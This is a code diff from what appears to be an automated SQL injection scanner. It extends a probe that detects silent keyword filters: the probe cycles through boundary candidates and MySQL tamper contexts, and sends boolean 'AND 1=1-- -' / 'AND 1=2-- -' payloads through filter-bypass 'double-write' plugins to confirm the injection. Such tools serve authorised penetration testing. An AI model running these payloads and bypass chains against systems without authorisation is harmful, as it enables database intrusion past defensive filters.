@@ -1,5 +1,6 @@
 import { buildInjectionRequest } from '../../engine/injection.js';
 import { stripEchoedPayload } from '../../engine/echoStrip.js';
+import { BOUNDARY_CANDIDATES } from '../../engine/detectorSupport/boundary.js';
 import { applyTampers } from '../tamper/applyTampers.js';
 import { chunkSimilarity } from '../statsHelper.js';
 
@@ -45,38 +46,68 @@ function stableAndDistinct(trueA, falseA, trueB, falseB, truePayload, falsePaylo
   };
 }
 
+/** @param {any} response @returns {boolean} */
+function isServerError(response) {
+  return !!response && response.status >= 500 && response.status <= 599;
+}
+
+/** @param {{orig:string,boundary:string,tamperCtx:any,send:(value:string)=>Promise<any>}} options @returns {Promise<{similarity:number}|null>} */
+async function probeDoubleWrite({ orig, boundary, tamperCtx, send }) {
+  const truePayload = applyTampers(`${orig}${boundary} AND 1=1-- -`, tamperCtx, FILTER_BYPASS_PLUGINS);
+  const falsePayload = applyTampers(`${orig}${boundary} AND 1=2-- -`, tamperCtx, FILTER_BYPASS_PLUGINS);
+  const [trueA, falseA] = await Promise.all([send(truePayload), send(falsePayload)]);
+  if (![trueA, falseA].every(usableProbeResponse)) return null;
+  if (chunkSimilarity(normalizedBody(trueA, truePayload), normalizedBody(falseA, falsePayload)) >= SIMILARITY_LIMIT) return null;
+  const [trueB, falseB] = await Promise.all([send(truePayload), send(falsePayload)]);
+  if (![trueB, falseB].every(usableProbeResponse)) return null;
+  const comparison = stableAndDistinct(trueA, falseA, trueB, falseB, truePayload, falsePayload);
+  return comparison.valid ? comparison : null;
+}
+
+/** @param {any} point @param {any} cfg @returns {{boundaries:string[],knownDbms:string|null,tamperCtxs:any[]}} */
+function probeContexts(point, cfg) {
+  const knownDbms = point.dbms || cfg.dbms || null;
+  return {
+    boundaries: point.boundary ? [point.boundary] : [...new Set(['', ...BOUNDARY_CANDIDATES])],
+    knownDbms,
+    tamperCtxs: knownDbms
+      ? [{ config: cfg, dbms: knownDbms }]
+      : [{ config: cfg }, { config: cfg, dbms: 'MySQL' }],
+  };
+}
+
 /**
  * 静默关键词过滤探针：原始 AND/-- 探针触发 5xx，但双写链的真假探针均 2xx 且稳定显著不同。
  * 只有同时满足这些条件才返回证据，避免仅凭 5xx 对所有点盲重跑。
  * @returns {Promise<object|null>}
  */
 export async function probeSilentKeywordFilter({ httpClient, target, point, config = {}, timeoutMs = 6000 }) {
-  const boundary = String(point.boundary ?? '');
-  if (!httpClient || !target || !point || !boundary) return null;
+  if (!httpClient || !target || !point) return null;
   const cfg = /** @type {any} */ (config || {});
   const orig = point.originalValue || '1';
-  const rawValue = `${orig}${boundary} AND 1=1-- -`;
-  const trueValue = `${orig}${boundary} AND 1=1-- -`;
-  const falseValue = `${orig}${boundary} AND 1=2-- -`;
-  const tamperCtx = { config: cfg, dbms: point.dbms || cfg.dbms };
-  const truePayload = applyTampers(trueValue, tamperCtx, FILTER_BYPASS_PLUGINS);
-  const falsePayload = applyTampers(falseValue, tamperCtx, FILTER_BYPASS_PLUGINS);
+  // 静默过滤会把普通闭合探测的真假响应一起变成固定 5xx，须用绕过链复核候选。
+  const { boundaries, knownDbms, tamperCtxs } = probeContexts(point, cfg);
   const send = (value) => sendProbeRequest(httpClient, target, point, value, cfg, timeoutMs);
-  const raw = await send(rawValue);
-  if (!raw || raw.status < 500 || raw.status > 599) return null;
-  const [trueA, falseA, trueB, falseB] = await Promise.all([
-    send(truePayload), send(falsePayload), send(truePayload), send(falsePayload),
-  ]);
-  if (![trueA, falseA, trueB, falseB].every(usableProbeResponse)) return null;
-  const comparison = stableAndDistinct(trueA, falseA, trueB, falseB, truePayload, falsePayload);
-  if (!comparison.valid) return null;
-  return {
-    point,
-    plugins: [...FILTER_BYPASS_PLUGINS],
-    rawStatus: raw.status,
-    similarity: comparison.similarity,
-    evidence: 'raw keyword probe 5xx; double-write true/false probes stable and distinct',
-  };
+  for (const boundary of boundaries) {
+    const rawValue = `${orig}${boundary} AND 1=1-- -`;
+    const raw = await send(rawValue);
+    if (!isServerError(raw)) continue;
+    for (const tamperCtx of tamperCtxs) {
+      const comparison = await probeDoubleWrite({ orig, boundary, tamperCtx, send });
+      if (!comparison) continue;
+      point.boundary = boundary;
+      return {
+        point,
+        boundary,
+        dbmsHint: !knownDbms && tamperCtx.dbms === 'MySQL' ? 'MySQL' : null,
+        plugins: [...FILTER_BYPASS_PLUGINS],
+        rawStatus: raw.status,
+        similarity: comparison.similarity,
+        evidence: 'raw keyword probe 5xx; double-write true/false probes stable and distinct',
+      };
+    }
+  }
+  return null;
 }
 
 /** @param {{points:any[],foundByPoint:Map<string,any>,httpClient:any,target:any,config?:object,timeoutMs?:number}} options @returns {Promise<object|null>} */
